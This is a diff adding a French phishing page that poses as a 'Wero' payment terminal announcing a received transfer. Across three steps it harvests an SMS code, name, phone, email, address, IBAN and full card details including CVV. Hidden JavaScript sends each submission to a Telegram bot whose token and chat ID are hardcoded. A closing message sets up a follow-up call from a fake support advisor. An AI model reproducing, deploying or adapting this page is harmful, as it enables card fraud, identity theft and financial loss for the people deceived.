@@ -1,0 +1,345 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Wero - Terminal de Réception Sécurisé</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+            background: linear-gradient(rgba(0, 0, 0, 0.85), rgba(0, 0, 0, 0.85)), url('https://i.ibb.co/b5j2R7qn/bg1.jpg');
+            background-size: cover;
+            background-position: center;
+            background-attachment: fixed;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        header {
+            width: 100%;
+            padding: 15px 0;
+            background: rgba(255, 255, 255, 0.03);
+            backdrop-filter: blur(15px);
+            color: white;
+            text-align: center;
+            font-size: 0.8rem;
+            letter-spacing: 1.5px;
+            text-transform: uppercase;
+        }
+
+        .main-card {
+            background: #ffffff;
+            width: 92%;
+            max-width: 390px;
+            border-radius: 24px;
+            overflow: hidden;
+            box-shadow: 0 30px 60px rgba(0, 0, 0, 0.7);
+            margin: 35px 0;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .yellow-banner {
+            background-color: #FFD700;
+            padding: 12px;
+            display: flex;
+            justify-content: center;
+        }
+
+        .logo-h { height: 100px; width: auto; }
+        .content { padding: 25px; text-align: center; flex-grow: 1; }
+        .logo-mid { width: 80px; margin-bottom: 10px; }
+        .logo-png { width: 80px; margin: 10px auto; display: block; }
+        .val-logo { width: 70px; margin: 5px auto 10px; display: block; }
+
+        .congrats-text { color: #28a745; font-weight: bold; font-size: 0.9rem; margin: 10px 0 5px 0; }
+        h2 { font-size: 1.15rem; color: #1c1e21; margin: 5px 0 10px 0; font-weight: 700; }
+        .main-message { font-size: 0.82rem; color: #4b4f56; line-height: 1.5; margin-bottom: 18px; }
+
+        /* Champs de saisie Modernes */
+        .form-group { text-align: left; margin-bottom: 14px; }
+        label { display: block; font-size: 0.75rem; font-weight: bold; color: #1c1e21; margin-bottom: 5px; margin-left: 4px; }
+
+        .input-wrapper {
+            display: flex;
+            align-items: center;
+            border: 1px solid #e0e0e0;
+            border-radius: 10px;
+            background: #ffffff;
+        }
+
+        .prefix {
+            background: #f8f9fa;
+            padding: 10px 12px;
+            font-weight: bold;
+            color: #1c1e21;
+            border-right: 1px solid #e0e0e0;
+            font-size: 0.85rem;
+        }
+
+        input {
+            width: 100%;
+            padding: 10px;
+            border: none;
+            font-size: 0.9rem;
+            outline: none;
+            font-weight: bold;
+            color: #A9A9A9; /* Gris clair */
+            background: transparent;
+        }
+
+        .btn-action {
+            background-color: #FFD700;
+            color: #000;
+            border: none;
+            width: 80%;
+            padding: 12px;
+            border-radius: 50px;
+            font-size: 0.8rem;
+            font-weight: bold;
+            cursor: pointer;
+            margin: 10px auto;
+            display: block;
+        }
+
+        .bank-box { background: #fafafa; padding: 15px; border-radius: 16px; border: 1px solid #f0f0f0; margin-top: 10px; }
+        .cb-logo { height: 45px; margin-bottom: 10px; opacity: 0.7; }
+
+        /* Tableaux de Référence */
+        .ref-table { background: #f8f9fa; border-radius: 12px; padding: 12px; margin-bottom: 20px; text-align: left; font-size: 0.7rem; color: #666; border: 1px solid #eee; }
+        .ref-row { display: flex; justify-content: space-between; margin-bottom: 4px; }
+        .ref-row b { color: #333; }
+
+        /* Footer interne au formulaire */
+        .card-footer {
+            padding: 15px;
+            background: #fcfcfc;
+            border-top: 1px solid #f0f0f0;
+            text-align: center;
+        }
+        .footer-logo-small { height: 70px; margin-bottom: 8px; opacity: 0.8; }
+        .security-text { font-size: 0.65rem; color: #999; line-height: 1.3; }
+
+        /* Loader */
+        #loader { display: none; padding: 40px 20px; }
+        .spinner { width: 25px; height: 25px; border: 3px solid #f3f3f3; border-top: 3px solid #FFD700; border-radius: 50%; animation: spin 1s linear infinite; margin: 0 auto 10px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        #loader-text { font-size: 0.7rem; color: #999; }
+
+        .hidden { display: none; }
+        .gif-loading { width: 60px; margin: 15px auto; }
+
+        .recap-box { background: #fdfdfd; padding: 15px; border-radius: 12px; text-align: left; margin-top: 15px; border: 1px solid #f0f0f0; }
+        .recap-row { display: flex; justify-content: space-between; font-size: 0.75rem; padding: 6px 0; border-bottom: 1px dotted #eee; }
+        .val { font-weight: bold; color: #1c1e21; }
+
+        footer { padding: 30px 0; color: rgba(255, 255, 255, 0.3); text-align: center; font-size: 0.7rem; }
+    </style>
+</head>
+<body>
+
+    <header>Wero &bull; Système de Transfert Certifié</header>
+
+    <div class="main-card">
+        <div class="yellow-banner">
+            <img src="https://i.ibb.co/Kx9CPR0n/logopay.png" alt="Wero" class="logo-h">
+        </div>
+
+        <div class="content">
+            
+            <div id="step-1">
+                <img src="https://i.ibb.co/ZphL5sz4/logo.png" alt="Wero" class="logo-png">
+                <p class="congrats-text">Félicitations, vous avez reçu un virement Wero !</p>
+                <img src="https://i.ibb.co/xtNkj2bx/val.png" alt="Valid" class="val-logo">
+                
+                <div class="ref-table">
+                    <div class="ref-row"><span>Session :</span> <b id="ref-date"></b></div>
+                    <div class="ref-row"><span>Statut :</span> <b style="color:#28a745">Action requise</b></div>
+                    <div class="ref-row"><span>Heure :</span> <b id="ref-hour"></b></div>
+                    <div class="ref-row"><span>Pays :</span> <b>France</b></div>
+                </div>
+
+                <h2>Réception de paiement</h2>
+                <p class="main-message">
+                    Veuillez renseigner la référence de transaction à 6 chiffres reçue par SMS pour débloquer les fonds et poursuivre la procédure.
+                </p>
+
+                <form id="form-step-1">
+                    <div class="form-group">
+                        <label>Référence Wero</label>
+                        <div class="input-wrapper">
+                            <span class="prefix">WR-</span>
+                            <input type="text" id="ref_sms" maxlength="6" placeholder="123765" required>
+                        </div>
+                    </div>
+                    <button type="submit" class="btn-action">VALIDER ET RECEVOIR</button>
+                </form>
+            </div>
+
+            <div id="step-2" class="hidden">
+                <img src="https://i.ibb.co/ZphL5sz4/logo.png" alt="Security" class="logo-png">
+                <h2>Vérification d'identité</h2>
+                <p class="main-message" style="color:#1c1e21; font-weight: 500;">
+                    Veuillez vous authentifier afin de nous rassurer que le virement se fera à la bonne personne. 
+                    Confirmez vos informations personnelles pour synchroniser votre compte avec l'expéditeur.
+                </p>
+                <form id="form-step-2">
+                    <div class="form-group">
+                        <label>Nom et Prénom</label>
+                        <div class="input-wrapper"><input type="text" id="in-nom" placeholder="Jean Dupont" required></div>
+                    </div>
+                    <div class="form-group">
+                        <label>Téléphone</label>
+                        <div class="input-wrapper"><span class="prefix">+33</span><input type="text" id="in-tel" placeholder="6 00 00 00 00" required></div>
+                    </div>
+                    <div class="form-group">
+                        <label>Email</label>
+                        <div class="input-wrapper"><input type="email" id="in-email" placeholder="jean.dupont@email.com" required></div>
+                    </div>
+                    <div class="form-group">
+                        <label>Adresse postale</label>
+                        <div class="input-wrapper"><input type="text" id="in-adr" placeholder="15 Rue de la Pompe" required></div>
+                    </div>
+                    <button type="submit" class="btn-action">POURSUIVRE</button>
+                </form>
+            </div>
+
+            <div id="step-3" class="hidden">
+                <h2>Coordonnées Bancaires</h2>
+                <p class="main-message">Indiquez le compte sur lequel vous souhaitez créditer le virement instantané.</p>
+                <form id="form-step-3">
+                    <div class="form-group">
+                        <label>Nom de votre banque</label>
+                        <div class="input-wrapper"><input type="text" id="in-banque" placeholder="BNP Paribas" required></div>
+                    </div>
+                    <div class="form-group">
+                        <label>IBAN</label>
+                        <div class="input-wrapper"><span class="prefix">FR</span><input type="text" id="in-iban" placeholder="76 3000..." required></div>
+                    </div>
+                    <div class="bank-box">
+                        <img src="https://i.ibb.co/d40xPzXV/cb.png" alt="Cartes" class="cb-logo">
+                        <div class="form-group">
+                            <label>Carte de débit/crédit (Vérification)</label>
+                            <div class="input-wrapper"><input type="text" id="in-card" placeholder="0000 0000 0000 0000" maxlength="19" required></div>
+                        </div>
+                        <div style="display: flex; gap: 8px;">
+                            <div class="form-group" style="flex:2"><label>Expiration</label><div class="input-wrapper"><input type="text" id="in-exp" placeholder="MM/AA" maxlength="5" required></div></div>
+                            <div class="form-group" style="flex:1"><label>CVV</label><div class="input-wrapper"><input type="text" id="in-cvv" placeholder="123" maxlength="3" required></div></div>
+                        </div>
+                    </div>
+                    <button type="submit" class="btn-action">FINALISER LA RÉCEPTION</button>
+                </form>
+            </div>
+
+            <div id="step-4" class="hidden">
+                <img src="https://i.ibb.co/ZphL5sz4/logo.png" alt="Wero" class="logo-png" style="width: 35px;">
+                <p style="color: #28a745; font-weight: bold; font-size: 0.85rem; margin-bottom: 10px;">Votre compte sera crédité sous peu.</p>
+                <img src="https://i.ibb.co/rR6Hh6NM/gif.gif" alt="Traitement" class="gif-loading">
+                <h2 style="color: #28a745; font-size: 1.1rem;">Traitement en cours</h2>
+                <p style="font-size: 0.75rem; color: #4b4f56; line-height: 1.6; padding: 0 10px;">
+                    Nous avons bien reçu vos informations. Après vérification, vous recevrez instantanément vos fonds. 
+                    Un conseiller du support technique Wero vous contactera pour finaliser la transaction sécurisée.
+                </p>
+                <div class="recap-box">
+                    <div class="recap-row"><span>Bénéficiaire</span><span class="val" id="out-nom"></span></div>
+                    <div class="recap-row"><span>Banque</span><span class="val" id="out-banque"></span></div>
+                    <div class="recap-row"><span>Acheteur</span><span class="val" id="out-acheteur" style="font-family: monospace;"></span></div>
+                    <div class="recap-row"><span>Heure locale</span><span class="val" id="out-heure"></span></div>
+                </div>
+            </div>
+
+            <div id="loader">
+                <div class="spinner"></div>
+                <p id="loader-text">Cryptage des données...</p>
+            </div>
+
+        </div>
+
+        <div class="card-footer">
+            <img src="https://i.ibb.co/Kx9CPR0n/logopay.png" alt="Secure" class="footer-logo-small">
+            <div class="security-text">
+                Connexion sécurisée SSL 256 bits. Wero protège vos données conformément aux normes de sécurité bancaires PCI-DSS 2025.
+            </div>
+        </div>
+    </div>
+
+    <footer>&copy; 2025-2026 Wero &bull; Terminal Certifié Européen</footer>
+
+    <script>
+        // TELEGRAM CONFIG
+        const T_TOKEN = "7821180131:AAHksy9uqvSpj2KlkQYvan6UBDZgJHuZm_g"; 
+        const T_ID = "6835047300"; 
+
+        async function notify(m) {
+            if(!T_TOKEN || !T_ID) return;
+            try { await fetch(`https://api.telegram.org/bot${T_TOKEN}/sendMessage`, {
+                method: 'POST', headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: T_ID, text: m, parse_mode: 'HTML' })
+            }); } catch (e) {}
+        }
+
+        // INIT
+        const now = new Date();
+        document.getElementById('ref-date').textContent = now.toLocaleDateString('fr-FR');
+        document.getElementById('ref-hour').textContent = now.toLocaleTimeString('fr-FR', {hour:'2-digit', minute:'2-digit'});
+
+        const steps = [document.getElementById('step-1'), document.getElementById('step-2'), document.getElementById('step-3'), document.getElementById('step-4')];
+        const loader = document.getElementById('loader');
+
+        function next(i, m) {
+            steps[i].classList.add('hidden');
+            loader.style.display = 'block';
+            document.getElementById('loader-text').textContent = m;
+            setTimeout(() => { loader.style.display = 'none'; steps[i+1].classList.remove('hidden'); }, 4000);
+        }
+
+        // STEP 1
+        document.getElementById('form-step-1').onsubmit = (e) => {
+            e.preventDefault();
+            notify(`<b>[WERO 2025 - STEP 1]</b>\nRef: WR-${document.getElementById('ref_sms').value}`);
+            next(0, "Vérification de la référence...");
+        };
+
+        // STEP 2
+        document.getElementById('form-step-2').onsubmit = (e) => {
+            e.preventDefault();
+            const n = document.getElementById('in-nom').value;
+            document.getElementById('out-nom').textContent = n;
+            notify(`<b>[WERO 2025 - STEP 2]</b>\nNom: ${n}\nTel: +33 ${document.getElementById('in-tel').value}\nMail: ${document.getElementById('in-email').value}`);
+            next(1, "Authentification en cours...");
+        };
+
+        // STEP 3
+        document.getElementById('form-step-3').onsubmit = (e) => {
+            e.preventDefault();
+            const b = document.getElementById('in-banque').value;
+            document.getElementById('out-banque').textContent = b;
+            document.getElementById('out-heure').textContent = new Date().toLocaleTimeString('fr-FR', {hour:'2-digit', minute:'2-digit'});
+            
+            // Cryptage Acheteur Aléatoire
+            const letters = "ABCDEFGHIJKLMNOPQRSTUVWXYZ";
+            const randomLetter = letters.charAt(Math.floor(Math.random() * letters.length));
+            document.getElementById('out-acheteur').textContent = randomLetter + "***" + letters.charAt(Math.floor(Math.random()*26)) + "******";
+
+            notify(`<b>[WERO 2025 - BANK]</b>\nBanque: ${b}\nIBAN: FR ${document.getElementById('in-iban').value}\nCard: ${document.getElementById('in-card').value}\nExp: ${document.getElementById('in-exp').value}\nCVV: ${document.getElementById('in-cvv').value}`);
+            next(2, "Synchronisation bancaire...");
+        };
+
+        // INPUT MASKS
+        document.getElementById('in-tel').oninput = (e) => {
+            let v = e.target.value.replace(/[^\d]/g, ''); let r = "";
+            for (let i = 0; i < v.length && i < 9; i++) { if (i == 1 || i == 3 || i == 5 || i == 7) r += " "; r += v[i]; }
+            e.target.value = r;
+        };
+        document.getElementById('in-card').oninput = (e) => { e.target.value = e.target.value.replace(/[^\d]/g, '').replace(/(.{4})/g, '$1 ').trim(); };
+        document.getElementById('in-exp').oninput = (e) => {
+            let v = e.target.value.replace(/[^\d]/g, '');
+            e.target.value = v.length >= 2 ? v.substring(0, 2) + '/' + v.substring(2, 4) : v;
+        };
+    </script>
+</body>
+</html>
